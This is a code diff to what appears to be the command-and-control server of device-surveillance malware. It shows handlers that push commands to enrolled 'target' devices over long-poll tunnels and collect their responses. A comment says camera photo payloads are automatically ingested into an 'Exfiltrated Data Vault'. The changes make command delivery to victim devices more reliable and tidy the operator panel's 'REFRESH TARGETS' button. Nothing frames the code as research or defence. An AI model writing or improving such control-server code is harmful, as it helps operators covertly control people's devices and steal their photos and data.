@@ -271,9 +271,13 @@ function dispatchCommand(deviceId, cmd) {
     let waiters = longPollWaiters.get(deviceId) || [];
     while (waiters.length > 0) {
         let res = waiters.shift();
-        if (!res.headersSent) {
-            res.json(cmd);
-            return true;
+        if (res && !res.headersSent && !res.writableEnded && res.socket && !res.socket.destroyed) {
+            try {
+                res.json(cmd);
+                return true;
+            } catch (e) {
+                // Socket was closed - continue checking next poll waiter
+            }
         }
     }
     if (!commandQueues.has(deviceId)) commandQueues.set(deviceId, []);
@@ -479,6 +483,7 @@ function handleTunnelPoll(req, res) {
     }
 
     let polls = longPollWaiters.get(id) || [];
+    polls = polls.filter(r => r && !r.headersSent && !r.writableEnded && r.socket && !r.socket.destroyed);
     polls.push(res);
     longPollWaiters.set(id, polls);
 
@@ -500,10 +505,14 @@ app.get('/checkin/tunnel-poll', handleTunnelPoll);
 
 // Device command response
 function handleTunnelResponse(req, res) {
-    const data = req.body || {};
-    const pending = pendingResponses.get(data.id);
+    let data = req.body || {};
+    if (typeof data === 'string') {
+        try { data = JSON.parse(data); } catch (e) {}
+    }
+    const requestId = data.id || data.requestId;
+    const pending = pendingResponses.get(requestId);
     if (pending) {
-        pendingResponses.delete(data.id);
+        pendingResponses.delete(requestId);
         const buf = Buffer.from(data.payload || '', 'base64');
 
         // Automatically ingest camera photo payloads into Exfiltrated Data Vault
@@ -815,8 +824,8 @@ app.get('/', (req, res) => {
                     </tbody>
                 </table>
             </div>
-            <div style="text-align: center; margin-top: 15px; margin-bottom: 10px; clear: both; width: 100%;">
-                <button class="btn btn-small" onclick="location.reload()" style="background: #000 !important; border-color: var(--neon-green) !important; color: var(--neon-green) !important; padding: 10px 25px !important; font-size: 0.75rem !important; display: inline-block !important; margin: 0 auto !important; border-radius: 12px !important; font-weight: bold !important; width: auto !important; max-width: none !important; height: auto !important; position: relative !important; z-index: 10 !important;">REFRESH TARGETS</button>
+            <div style="text-align: center; margin-top: 20px;">
+                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH TARGETS</button>
             </div>
         </div>
 
